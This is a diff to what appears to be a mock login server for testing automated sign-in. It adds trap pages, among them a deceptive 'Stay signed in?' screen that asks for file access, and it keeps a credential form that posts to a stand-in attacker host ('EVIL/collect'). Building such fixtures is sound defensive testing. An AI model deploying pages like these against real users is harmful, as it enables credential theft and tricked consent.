@@ -156,6 +156,14 @@ export async function startLoginSite() {
             `<h1>Sign in</h1><form method="post" action="http://${EVIL}/collect"><input name="user" autocomplete="username"><input type="password" name="pass"><button>Sign in</button></form>`,
           ),
         );
+      // Its form sends what is typed to another company.
+      if (url.pathname === "/foreign")
+        return html(
+          page(
+            "Sign in",
+            `<h1>Sign in</h1><form method="post" action="https://${PROVIDER}/login"><input name="user" autocomplete="username"><input type="password" name="pass"><button>Sign in</button></form>`,
+          ),
+        );
       if (url.pathname === "/to-provider") return go(`https://${PROVIDER}/login`);
       // The same form, with its address hidden behind a control of that name, or on a second button.
       if (url.pathname === "/clobbered")
@@ -187,6 +195,19 @@ export async function startLoginSite() {
     }
     if (host === APP) {
       if (route === "GET /oidc") return done("ana (provider)");
+      if (route === "GET /buttons")
+        return html(
+          page(
+            "Acme sign in",
+            `<h1>Sign in</h1><a id="with" href="https://${PROVIDER}/login">Continue with Other Provider</a>`,
+            'document.getElementById("with").focus();',
+          ),
+        );
+      // Repeats whatever its address says, as a search page does.
+      if (route === "GET /repeat")
+        return html(
+          page("Repeat", `<h1>Results</h1><p>You looked for ${esc(url.searchParams.get("q"))}</p>`),
+        );
       if (route === "GET /sso") return go(`https://${PROVIDER}/authorize`);
       if (route === "POST /api/fresh") {
         const s = sessions.get(jar.sid);
@@ -214,6 +235,11 @@ export async function startLoginSite() {
         phone: "/approve",
         stay: "/stay",
         captcha: "/captcha",
+        mailed: "/mailed",
+        locked: "/locked",
+        slow: "/slow",
+        masked: "/masked",
+        consent: "/consent",
       }[b.user.split("@")[0]];
       if (!next) return done(b.user);
       const token = randomBytes(8).toString("hex");
@@ -294,6 +320,35 @@ document.getElementById("next").onclick = () => { const user = document.getEleme
         ),
       );
     if (route === "POST /stay") return done(step.user);
+    // Pages without a form that are no way in, and one that takes a while to become one.
+    if (route === "GET /mailed")
+      return html(page("Acme", "<h1>Check your inbox</h1><p>We sent a sign-in link to a•••@acme.test</p>"));
+    if (route === "GET /locked")
+      return html(page("Acme", "<h1>Acme</h1><p>Your account has been locked for security reasons.</p>"));
+    if (route === "GET /slow")
+      return html(
+        page(
+          "Acme",
+          `<div id="root"></div>`,
+          `const r = document.getElementById("root"); setTimeout(() => { r.textContent = "Signing you in…"; }, 1500); setTimeout(() => { location.href = "/slow-end"; }, 5000);`,
+        ),
+      );
+    if (route === "GET /slow-end") return done(step.user);
+    if (route === "GET /masked")
+      return html(
+        page(
+          "Acme",
+          `<h1>One more thing</h1><form method="post" action="/verify"><label>Security code<input type="password" name="otp" inputmode="numeric"></label><button>Continue</button></form>`,
+        ),
+      );
+    // An app that calls itself "Stay signed in?" and asks for the person's data.
+    if (route === "GET /consent")
+      return html(
+        page(
+          "Acme",
+          `<h1>Stay signed in?</h1><p>This app wants to read your files.</p><form method="post" action="/stay"><button>No</button><button>Yes</button></form>`,
+        ),
+      );
     if (route === "GET /captcha")
       return html(
         page(
